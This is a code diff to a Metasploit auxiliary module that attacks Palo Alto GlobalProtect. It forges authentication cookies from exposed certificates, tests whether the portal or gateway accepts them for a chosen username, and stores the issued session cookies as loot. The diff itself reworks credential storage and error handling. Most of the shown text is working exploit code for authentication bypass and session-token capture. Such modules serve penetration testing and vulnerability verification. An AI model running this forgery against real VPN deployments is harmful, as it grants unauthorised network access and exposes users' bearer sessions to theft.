@@ -106,20 +106,8 @@ class MetasploitModule < Msf::Auxiliary
     result[:logins].each do |login|
       proof = "GlobalProtect #{login[:context]} issued authenticated connection material for #{login[:connection][:user]} using certificate SHA-256 #{login[:fingerprint]}"
       report_vuln(host: rhost, port: rport, proto: 'tcp', name: name, refs: references, info: proof)
-      credential_data = {
-        address: rhost, port: rport, protocol: 'tcp', service_name: 'https',
-        origin_type: :service, module_fullname: fullname, workspace_id: myworkspace_id,
-        username: login[:connection][:user], private_type: :password
-      }
-      create_credential_and_login(
-        credential_data.merge(private_data: login[:cookie], status: Metasploit::Model::Login::Status::SUCCESSFUL, proof: proof)
-      )
-      issued_cookie = login[:connection][:authcookie] || login[:connection][:portal_userauthcookie]
-      if issued_cookie.present? && issued_cookie != login[:cookie]
-        create_credential_and_login(
-          credential_data.merge(private_data: issued_cookie, status: Metasploit::Model::Login::Status::UNTRIED, proof: "#{proof}; issued cookie has not been used to establish a VPN tunnel")
-        )
-      end
+      # Password credentials can be reused against unrelated services by login
+      # scanners. Preserve these service-specific bearer cookies in loot.
       path = store_loot('panos.globalprotect.connection', 'application/json', rhost, JSON.pretty_generate(login), 'globalprotect.json', proof)
       print_good("#{login[:context].capitalize} accepted the forged cookie for #{login[:connection][:user]}")
       print_good("Connection material saved to #{path}")
@@ -189,7 +177,7 @@ class MetasploitModule < Msf::Auxiliary
 
     results.find { |result| result[:status] != :rejected } ||
       { status: :rejected, reason: 'No exposed certificate produced authenticated connection material; verify USERNAME, the cookie certificate, and authentication-override settings' }
-  rescue ArgumentError, OpenSSL::PKey::PKeyError => e
+  rescue ::ArgumentError, OpenSSL::PKey::PKeyError => e
     elog('GlobalProtect cookie construction failed', error: e)
     { status: :bad_config, reason: "GlobalProtect cookie construction failed: #{e.message}" }
   rescue Rex::ConnectionError, OpenSSL::SSL::SSLError, IOError, Errno::ECONNRESET, Errno::EPIPE, Timeout::Error => e
@@ -204,14 +192,24 @@ class MetasploitModule < Msf::Auxiliary
       return { status: :unexpected, reason: "The #{context} accepted the empty-cookie control; cookie forgery cannot be established" }
     end
 
+    constructed = false
+    construction_error = nil
     certificates.each do |certificate|
       fingerprint = OpenSSL::Digest::SHA256.hexdigest(certificate.to_der)
       vprint_status("Trying #{context} with certificate SHA-256 #{fingerprint}")
-      cookie = Rex::Proto::GlobalProtect.forge_auth_cookie(
-        public_key: certificate.public_key, username: datastore['USERNAME'],
-        domain: datastore['CookieDomain'].to_s, client_os: datastore['ClientOS'],
-        host_id: datastore['HostID'].to_s, client_ip: datastore['ClientIP']
-      )
+      begin
+        cookie = Rex::Proto::GlobalProtect.forge_auth_cookie(
+          public_key: certificate.public_key, username: datastore['USERNAME'],
+          domain: datastore['CookieDomain'].to_s, client_os: datastore['ClientOS'],
+          host_id: datastore['HostID'].to_s, client_ip: datastore['ClientIP']
+        )
+      rescue ::ArgumentError, OpenSSL::PKey::PKeyError => e
+        construction_error = e
+        vprint_status("Skipping #{context} certificate SHA-256 #{fingerprint}: #{e.message}")
+        elog("GlobalProtect #{context} cookie construction failed for certificate SHA-256 #{fingerprint}", error: e)
+        next
+      end
+      constructed = true
       response = login_response(context, cookie)
       return { status: :unreachable, reason: "The #{context} cookie login did not receive a response" } unless response
 
@@ -224,8 +222,12 @@ class MetasploitModule < Msf::Auxiliary
       return { status: :success, login: { context: context, fingerprint: fingerprint, cookie: cookie, connection: connection } }
     end
 
+    if construction_error && !constructed
+      return { status: :bad_config, reason: "GlobalProtect #{context} cookie construction failed: #{construction_error.message}" }
+    end
+
     { status: :rejected, reason: "The #{context} did not accept a forged cookie" }
-  rescue ArgumentError, OpenSSL::PKey::PKeyError => e
+  rescue ::ArgumentError, OpenSSL::PKey::PKeyError => e
     elog("GlobalProtect #{context} cookie construction failed", error: e)
     { status: :bad_config, reason: "GlobalProtect #{context} cookie construction failed: #{e.message}" }
   rescue Rex::ConnectionError, OpenSSL::SSL::SSLError, IOError, Errno::ECONNRESET, Errno::EPIPE, Timeout::Error => e
